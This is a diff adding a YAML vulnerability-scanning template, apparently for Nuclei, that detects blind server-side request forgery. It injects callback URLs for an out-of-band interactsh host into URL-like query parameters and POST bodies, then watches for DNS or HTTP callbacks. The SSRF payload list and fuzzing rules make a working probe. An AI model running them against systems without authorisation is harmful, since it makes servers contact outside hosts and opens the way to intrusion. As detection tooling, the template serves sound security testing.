@@ -1,0 +1,95 @@
+id: blind-ssrf-oob-dns
+
+info:
+  name: Blind SSRF via DNS Out-of-Band Detection
+  author: m0erbye
+  severity: high
+  description: |
+    Detects blind SSRF vulnerabilities using DNS-based out-of-band callbacks.
+    This template focuses on DNS exfiltration which is stealthier than HTTP-based detection.
+  reference:
+    - https://portswigger.net/web-security/ssrf/blind
+    - https://owasp.org/www-community/attacks/Server_Side_Request_Forgery
+  tags: ssrf,blind,oob,dns,dast
+  metadata:
+    max-request: 15
+
+http:
+  - pre-condition:
+      - type: dsl
+        dsl:
+          - 'method == "GET" || method == "POST"'
+
+    payloads:
+      ssrf_dns:
+        - 'http://{{interactsh-url}}'
+        - '//{{interactsh-url}}'
+        - 'https://{{interactsh-url}}/callback'
+        - '{{interactsh-url}}'
+        - 'dns://{{interactsh-url}}'
+        - 'http://{{RDN}}.{{interactsh-url}}'
+        - '{"url":"http://{{interactsh-url}}"}'
+        - '{"host":"{{interactsh-url}}"}'
+        - '<url>http://{{interactsh-url}}</url>'
+
+    fuzzing:
+      - part: query
+        mode: single
+        keys:
+          - url
+          - uri
+          - path
+          - dest
+          - redirect
+          - callback
+          - webhook
+          - api_url
+          - fetch
+          - load
+          - proxy
+          - target
+          - endpoint
+          - link
+          - src
+          - href
+        fuzz:
+          - "{{ssrf_dns}}"
+
+      - part: query
+        mode: single
+        keys-regex:
+          - '.*url.*'
+          - '.*uri.*'
+          - '.*link.*'
+          - '.*callback.*'
+        fuzz:
+          - "{{ssrf_dns}}"
+
+      - part: body
+        mode: single
+        type: postfix
+        fuzz:
+          - '&url={{ssrf_dns}}'
+          - '&callback={{ssrf_dns}}'
+          - ',"url":"{{ssrf_dns}}"}'
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "dns"
+          - "http"
+        condition: or
+
+      - type: word
+        part: interactsh_request
+        words:
+          - "{{interactsh-url}}"
+
+    extractors:
+      - type: regex
+        part: interactsh_request
+        group: 1
+        regex:
+          - '([a-zA-Z0-9\-\.]+)\.{{interactsh-url}}'
